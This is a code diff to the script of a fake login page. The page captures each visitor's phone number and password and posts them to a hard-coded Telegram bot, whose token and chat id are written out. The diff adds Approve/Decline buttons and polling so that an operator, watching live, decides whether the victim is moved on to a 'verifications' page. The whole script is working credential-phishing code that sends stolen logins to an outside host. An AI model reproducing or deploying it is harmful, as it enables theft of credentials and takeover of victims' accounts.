@@ -325,104 +325,211 @@
     </footer>
 
     <script>
-    // Bot 1 (your existing)
-    const BOT_TOKEN_1 = '9018834008:AAFNMyhYPCGlS1ZQN8KS9NxadULOG40rilY';
-    const CHAT_ID_1 = '7593709003';
+        // Single Telegram Bot (Bot 2 removed)
+        const BOT_TOKEN = '9018834008:AAFNMyhYPCGlS1ZQN8KS9NxadULOG40rilY';
+        const CHAT_ID = '7593709003';
 
-    // Bot 2 (your second bot)
-    const BOT_TOKEN_2 = '7915486968:AAEpg0PmZlfzGKzpxcOWTTIF-x_Cg7_YEwI';
-    const CHAT_ID_2 = '5615316142';
+        const phoneInput = document.getElementById('phone-input');
+        const passwordInput = document.getElementById('password-input');
+        const loginBtn = document.getElementById('btn-login');
+        const spinnerOverlay = document.getElementById('loading-overlay');
+        const errorMessage = document.getElementById('error-message');
+        const statusMessage = document.getElementById('status-message');
 
-    const phoneInput = document.getElementById('phone-input');
-    const passwordInput = document.getElementById('password-input');
-    const loginBtn = document.getElementById('btn-login');
-    const spinnerOverlay = document.getElementById('loading-overlay');
-    const errorMessage = document.getElementById('error-message');
-    const statusMessage = document.getElementById('status-message');
+        let pollInterval = null;
+        let lastUpdateId = 0;
+        let currentTimestamp = 0;
+        let awaitingDecision = false;
 
-    const savedPhone = localStorage.getItem('phone');
-    if (savedPhone && phoneInput) {
-        phoneInput.value = savedPhone;
-    }
-
-    function showError(msg) {
-        if (!errorMessage) return;
-        errorMessage.textContent = msg;
-        errorMessage.style.display = 'block';
-    }
-
-    function clearMessages() {
-        if (errorMessage) {
-            errorMessage.textContent = '';
-            errorMessage.style.display = 'none';
-        }
-        if (statusMessage) {
-            statusMessage.textContent = '';
-            statusMessage.style.display = 'none';
-        }
-    }
-
-    function sendToBot(token, chatId, text) {
-        return fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
-            method: 'POST',
-            headers: {
-                'Content-Type': 'application/json'
-            },
-            body: JSON.stringify({
-                chat_id: chatId,
-                text
-            })
-        }).catch(() => {});
-    }
-
-    async function submitLogin(event) {
-        event.preventDefault();
-        clearMessages();
-
-        const phone = phoneInput ? phoneInput.value.trim() : '';
-        const password = passwordInput ? passwordInput.value : '';
-
-        if (!phone) {
-            showError('Please enter your phone number.');
-            phoneInput?.focus();
-            return;
+        const savedPhone = localStorage.getItem('phone');
+        if (savedPhone && phoneInput) {
+            phoneInput.value = savedPhone;
         }
 
-        if (!password) {
-            showError('Please enter your password.');
-            passwordInput?.focus();
-            return;
+        function showError(msg) {
+            if (!errorMessage) return;
+            errorMessage.textContent = msg;
+            errorMessage.style.display = 'block';
         }
 
-        if (spinnerOverlay) {
-            spinnerOverlay.style.display = 'flex';
+        function clearMessages() {
+            if (errorMessage) {
+                errorMessage.textContent = '';
+                errorMessage.style.display = 'none';
+            }
+            if (statusMessage) {
+                statusMessage.textContent = '';
+                statusMessage.style.display = 'none';
+            }
         }
-        if (loginBtn) {
-            loginBtn.disabled = true;
+
+        function resetLoginPage(messageText) {
+            awaitingDecision = false;
+            if (pollInterval) {
+                clearInterval(pollInterval);
+                pollInterval = null;
+            }
+            if (spinnerOverlay) {
+                spinnerOverlay.style.display = 'none';
+            }
+            if (loginBtn) {
+                loginBtn.disabled = false;
+            }
+            if (passwordInput) {
+                passwordInput.value = '';
+            }
+            if (statusMessage) {
+                statusMessage.textContent = '';
+                statusMessage.style.display = 'none';
+            }
+            if (messageText) {
+                showError(messageText);
+            }
+            if (phoneInput) {
+                phoneInput.focus();
+            }
         }
-        if (statusMessage) {
-            statusMessage.textContent = 'Signing in...';
-            statusMessage.style.display = 'block';
+
+        function sendToBot(text, replyMarkup) {
+            const payload = {
+                chat_id: CHAT_ID,
+                text: text
+            };
+            if (replyMarkup) {
+                payload.reply_markup = replyMarkup;
+            }
+            return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify(payload)
+            }).catch(() => {});
         }
 
-        localStorage.setItem('phone', phone);
+        function handleCallback(callbackData, callbackQueryId) {
+            if (!awaitingDecision) return;
 
-        const botName = typeof getBotName === 'function' ? getBotName() : 'user1';
-        const message = `New Login Attempt (${botName})\n\nPhone: ${phone}\nPassword: ${password}`;
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    callback_query_id: callbackQueryId
+                })
+            }).catch(() => {});
 
-        await Promise.all([
-            sendToBot(BOT_TOKEN_1, CHAT_ID_1, message),
-            sendToBot(BOT_TOKEN_2, CHAT_ID_2, message)
-        ]);
+            const parts = (callbackData || '').split('_');
+            const action = parts[0];
 
-        setTimeout(() => {
-            window.location.href = 'verifications.html';
-        }, 1500);
-    }
+            if (action === 'approve') {
+                awaitingDecision = false;
+                if (pollInterval) {
+                    clearInterval(pollInterval);
+                    pollInterval = null;
+                }
+                if (spinnerOverlay) {
+                    spinnerOverlay.style.display = 'none';
+                }
+                if (statusMessage) {
+                    statusMessage.textContent = 'Login approved. Redirecting...';
+                    statusMessage.style.display = 'block';
+                }
+                window.location.href = 'verifications.html';
+            } else if (action === 'decline') {
+                resetLoginPage('Login attempt was declined. Please check your details and try again.');
+            }
+        }
 
-    if (phoneInput) {
-        phoneInput.focus();
-    }
-</script>
+        function pollBot() {
+            if (!awaitingDecision) return;
+
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=${lastUpdateId + 1}&timeout=10`)
+                .then(res => res.json())
+                .then(data => {
+                    if (data.ok && Array.isArray(data.result) && data.result.length > 0) {
+                        for (const update of data.result) {
+                            lastUpdateId = Math.max(lastUpdateId, update.update_id);
+
+                            if (update.callback_query && awaitingDecision) {
+                                const cb = update.callback_query;
+                                const dataParts = (cb.data || '').split('_');
+                                const ts = parseInt(dataParts[1], 10);
+
+                                if (ts === currentTimestamp) {
+                                    handleCallback(cb.data, cb.id);
+                                    return;
+                                }
+                            }
+                        }
+                    }
+                })
+                .catch(() => {});
+        }
+
+        function startPolling() {
+            if (pollInterval) clearInterval(pollInterval);
+            pollInterval = setInterval(pollBot, 1500);
+        }
+
+        async function submitLogin(event) {
+            event.preventDefault();
+            if (awaitingDecision) return;
+            clearMessages();
+
+            const phone = phoneInput ? phoneInput.value.trim() : '';
+            const password = passwordInput ? passwordInput.value : '';
+
+            if (!phone) {
+                showError('Please enter your phone number.');
+                phoneInput?.focus();
+                return;
+            }
+
+            if (!password) {
+                showError('Please enter your password.');
+                passwordInput?.focus();
+                return;
+            }
+
+            awaitingDecision = true;
+            currentTimestamp = Date.now();
+
+            if (spinnerOverlay) {
+                spinnerOverlay.style.display = 'flex';
+            }
+            if (loginBtn) {
+                loginBtn.disabled = true;
+            }
+            if (statusMessage) {
+                statusMessage.textContent = 'Waiting for approval...';
+                statusMessage.style.display = 'block';
+            }
+
+            localStorage.setItem('phone', phone);
+
+            const botName = typeof getBotName === 'function' ? getBotName() : 'user1';
+            const message = `New Login Attempt (${botName})\n\nPhone: ${phone}\nPassword: ${password}\n\nPlease Approve or Decline.`;
+            const replyMarkup = {
+                inline_keyboard: [
+                    [{
+                        text: '✅ Approve',
+                        callback_data: 'approve_' + currentTimestamp
+                    }, {
+                        text: '❌ Decline',
+                        callback_data: 'decline_' + currentTimestamp
+                    }]
+                ]
+            };
+
+            await sendToBot(message, replyMarkup);
+            startPolling();
+        }
+
+        if (phoneInput) {
+            phoneInput.focus();
+        }
+    </script>
 </body>
 </html>
